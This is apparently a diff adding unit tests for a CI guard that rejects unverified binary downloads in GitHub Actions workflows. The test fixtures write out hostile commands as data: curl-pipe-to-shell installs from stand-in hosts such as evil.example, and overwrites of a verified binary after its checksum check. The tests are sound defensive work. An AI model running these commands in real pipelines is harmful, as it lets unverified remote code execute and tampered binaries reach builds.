@@ -3,6 +3,7 @@ import importlib.util
 import http.client
 import json
 from pathlib import Path
+import re
 import subprocess
 import sys
 import socket
@@ -457,6 +458,145 @@ class CiToolCoolingTests(unittest.TestCase):
       module.parse_ci_binaries(texts)
     # unrelated expression-valued checksums stay legal
     module.parse_ci_binaries(workflow_texts(extra="      - run: sha=$(sha256sum \"$f\" | awk '{print $1}')\n"))
+
+  def _after_check(self, tool, cmd):
+    texts = workflow_texts()
+    line = f"          echo \"${{{module.CI_BINARIES[tool]['sha_var']}}}  /tmp/{tool}.bin\" | sha256sum -c -\n"
+    lint = ".github/workflows/lint.yml"
+    self.assertIn(line, texts[lint])
+    texts[lint] = texts[lint].replace(line, line + f"          {cmd}\n", 1)
+    return texts
+
+  def test_unverified_downloads_are_rejected(self):
+    cases = {
+      "curl -o new tool": ("      - run: curl -fsSL -o /usr/local/bin/trivy https://github.com/a/b/releases/download/v1/trivy\n", "not a registered"),
+      "wget -O": ("      - run: wget -O /tmp/z https://evil.example/z\n", "not a registered"),
+      "curl | sh": ("      - run: curl -fsSL https://raw.githubusercontent.com/a/b/v1/install.sh | sh\n", "piped into a shell"),
+      "curl | sudo bash": ("      - run: curl -fsSL https://x.example/i | sudo bash -s\n", "piped into a shell"),
+      "sh -c $(curl)": ("      - run: sh -c \"$(curl -fsSL https://x.example/i)\"\n", "piped into a shell"),
+      "absolute path curl": ("      - run: /usr/bin/curl -fsSL -o /tmp/z https://e.example/z\n", "not a registered"),
+      "Invoke-WebRequest": ("      - run: Invoke-WebRequest https://e.example/z -OutFile z\n", "not a registered"),
+      "gh release download": ("      - run: gh release download v1 -R a/b\n", "not a registered"),
+      "gh api": ("      - run: gh api repos/a/b/releases/assets/1 -H 'Accept: application/octet-stream' > z\n", "not a registered"),
+      "curl without a URL literal": ("      - run: curl -fsSL -o /tmp/z \"$URL\"\n", "not a registered"),
+      "curl on a continuation line": ("      - run: |\n          curl -fsSL \\\n            https://e.example/z -o /tmp/z\n", "not a registered"),
+    }
+    for label, (extra, reason) in cases.items():
+      with self.subTest(label=label), self.assertRaisesRegex(ValueError, reason):
+        module.parse_ci_binaries(workflow_texts(extra=extra))
+    texts = workflow_texts()
+    texts[".github/actions/setup/action.yml"] = "    steps:\n      - shell: bash\n        run: curl -fsSL https://e.example/i | bash\n"
+    with self.assertRaisesRegex(ValueError, "piped into a shell"):
+      module.parse_ci_binaries(texts)
+
+  def test_registered_download_must_be_the_verified_file_and_single(self):
+    lint = ".github/workflows/lint.yml"
+    texts = workflow_texts()
+    url = "https://github.com/mikefarah/yq/releases/download/${YQ_VERSION}/" + ASSETS["yq"]
+    out = f'curl -fsSL -o /tmp/yq.bin \\\n            "{url}"\n'
+    self.assertIn(out, texts[lint])
+    for label, repl in {
+      "--output instead of -o": f'curl -fsSL --output /tmp/yq.bin "{url}"\n',
+      "second URL on the same command": f'curl -fsSL -o /tmp/yq.bin "{url}" -o /tmp/e https://evil.example/e\n',
+      "download after the check": "",
+    }.items():
+      with self.subTest(label=label):
+        t = dict(texts)
+        if label == "download after the check":
+          chk = [ln for ln in t[lint].splitlines(True) if "YQ_SHA256}" in ln and "sha256sum" in ln][0]
+          t[lint] = t[lint].replace(out, "", 1).replace(chk, chk + f'          curl -fsSL -o /tmp/yq.bin "{url}"\n', 1)
+        else:
+          t[lint] = t[lint].replace(out, repl, 1)
+        with self.assertRaises(ValueError):
+          module.parse_ci_binaries(t)
+
+  def test_download_and_check_in_different_steps_are_rejected(self):
+    lint = ".github/workflows/lint.yml"
+    texts = workflow_texts()
+    chk = [ln for ln in texts[lint].splitlines(True) if "YQ_SHA256}" in ln and "sha256sum" in ln][0]
+    texts[lint] = texts[lint].replace(chk, "      - name: later\n        run: |\n          true\n          true\n          true\n" + chk, 1)
+    with self.assertRaisesRegex(ValueError, "same step"):
+      module.parse_ci_binaries(texts)
+
+  def test_verified_file_overwritten_after_check_is_rejected(self):
+    cases = {
+      "redirect": "echo evil > /tmp/yq.bin",
+      "append redirect": "echo evil >> /tmp/yq.bin",
+      "cp": "cp /tmp/yq2 /tmp/yq.bin",
+      "sudo mv": "sudo mv -f /tmp/yq2 /tmp/yq.bin",
+      "install": "install -m 0755 /tmp/yq2 /tmp/yq.bin",
+      "tee": "echo evil | tee /tmp/yq.bin",
+      "dd": "dd if=/tmp/yq2 of=/tmp/yq.bin",
+      "sed -i": "sed -i s/a/b/ /tmp/yq.bin",
+    }
+    for label, cmd in cases.items():
+      with self.subTest(label=label), self.assertRaisesRegex(ValueError, "overwritten after its sha256sum"):
+        module.parse_ci_binaries(self._after_check("yq", cmd))
+    # reading or installing the verified file elsewhere is fine
+    module.parse_ci_binaries(self._after_check("yq", "sudo install -m 0755 /tmp/yq.bin /usr/local/bin/yq"))
+    module.parse_ci_binaries(self._after_check("yq", "tar -xzf /tmp/yq.bin -C /tmp yq"))
+
+  def test_issue_987_probes_are_rejected(self):
+    # the three bypasses reproduced by the #988 review
+    for cmd in ("curl -fsSL --output /tmp/yq.bin https://evil.example/yq", "curl -fsSL https://evil.example/yq > /tmp/yq.bin",
+                "curl -fsSL -o /tmp/yq2 https://evil.example/yq; cp /tmp/yq2 /tmp/yq.bin"):
+      with self.subTest(cmd=cmd), self.assertRaises(ValueError):
+        module.parse_ci_binaries(self._after_check("yq", cmd))
+
+  def test_allowlisted_fetch_that_writes_a_verified_file_is_still_rejected(self):
+    cmd = "wget -q -O /tmp/yq.bin https://allowed.example/yq"
+    saved = module.CI_FETCH_ALLOWLIST
+    module.CI_FETCH_ALLOWLIST = saved + [(".github/workflows/lint.yml", r"wget -q -O /tmp/yq\.bin https://allowed\.example/yq", "test fixture")]
+    try:
+      with self.assertRaisesRegex(ValueError, "overwritten after its sha256sum"):
+        module.parse_ci_binaries(self._after_check("yq", cmd))
+    finally:
+      module.CI_FETCH_ALLOWLIST = saved
+
+  def test_allowlist_entry_needs_a_reason_and_passes_its_fetch(self):
+    saved = module.CI_FETCH_ALLOWLIST
+    extra = "      - run: curl -fsS http://localhost:8080/healthz\n"
+    entry = (".github/workflows/lint.yml", r"curl -fsS http://localhost:8080/healthz", "local health probe")
+    try:
+      with self.assertRaises(ValueError):
+        module.parse_ci_binaries(workflow_texts(extra=extra))
+      module.CI_FETCH_ALLOWLIST = saved + [entry]
+      module.parse_ci_binaries(workflow_texts(extra=extra))
+      # the entry covers only its own command: a pipe into a shell or another URL is still rejected
+      for bad in ("curl -fsS http://localhost:8080/healthz | sh", "curl -fsS http://localhost:8080/other"):
+        with self.subTest(bad=bad), self.assertRaises(ValueError):
+          module.parse_ci_binaries(workflow_texts(extra=f"      - run: {bad}\n"))
+      # an entry for another workflow does not apply here
+      module.CI_FETCH_ALLOWLIST = saved + [(".github/workflows/other.yml", entry[1], entry[2])]
+      with self.assertRaises(ValueError):
+        module.parse_ci_binaries(workflow_texts(extra=extra))
+      for reason in ("", "   ", None):
+        module.CI_FETCH_ALLOWLIST = saved + [(entry[0], entry[1], reason)]
+        with self.subTest(reason=reason), self.assertRaisesRegex(ValueError, "empty or invalid reason"):
+          module.parse_ci_binaries(workflow_texts(extra=extra))
+    finally:
+      module.CI_FETCH_ALLOWLIST = saved
+
+  def test_every_shipped_allowlist_entry_has_a_reason_and_is_used(self):
+    root = Path(__file__).resolve().parents[3]
+    for wf, rx, reason in module.CI_FETCH_ALLOWLIST:
+      self.assertTrue(reason.strip(), wf)
+      text = (root / wf).read_text(encoding="utf-8")
+      used = [seg for _, line in (x for st in module._steps(text) for x in st) for seg in module._fetch_segments(line) if re.fullmatch(rx, seg.strip())]
+      self.assertTrue(used, f"allowlist entry matches nothing in {wf}: {rx}")
+
+  def test_current_workflows_pass_the_download_guard(self):
+    root = Path(__file__).resolve().parents[3]
+    texts = {
+      p.relative_to(root).as_posix(): p.read_text(encoding="utf-8")
+      for d in (root / module.WORKFLOW_DIR, root / module.ACTIONS_DIR) if d.is_dir()
+      for p in sorted(d.rglob("*.y*ml"))
+    }
+    self.assertEqual(len(module.parse_ci_binaries(texts)), len(module.CI_BINARIES))
+
+  def test_base_mode_ignores_download_bypasses(self):
+    # D-BINARY-BASE: the base tree is parsed non-strict, so an old bypass never blocks a repairing PR
+    self.assertEqual(len(module.parse_ci_binaries(workflow_texts(extra="      - run: curl https://e.example/i | sh\n"), strict=False)), 5)
 
   def test_collect_entries_scans_actions_dir_recursively(self):
     with tempfile.TemporaryDirectory() as tmp:
